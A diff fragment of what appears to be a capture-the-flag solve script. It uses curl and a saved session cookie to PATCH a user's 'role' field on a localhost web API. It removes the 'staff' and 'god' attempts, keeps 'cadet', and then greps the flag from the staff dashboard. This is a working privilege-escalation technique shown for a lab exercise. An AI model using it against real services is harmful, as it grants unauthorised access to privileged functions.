@@ -159,16 +159,6 @@ curl -s -X PATCH http://localhost:4942/api/profile \
   -H "Content-Type: application/json" \
   -d '{"role":"cadet"}'
 
-curl -s -X PATCH http://localhost:4942/api/profile \
-  -b /tmp/benjamin_cookies.txt \
-  -H "Content-Type: application/json" \
-  -d '{"role":"staff"}'
-
-curl -s -X PATCH http://localhost:4942/api/profile \
-  -b /tmp/benjamin_cookies.txt \
-  -H "Content-Type: application/json" \
-  -d '{"role":"god"}'
-
 # Flag appears on staff dashboard at cadet or higher
 curl -s -b /tmp/benjamin_cookies.txt http://localhost:4942/staff/dashboard \
   | grep -oE 'FLAG\{[^}]+\}'
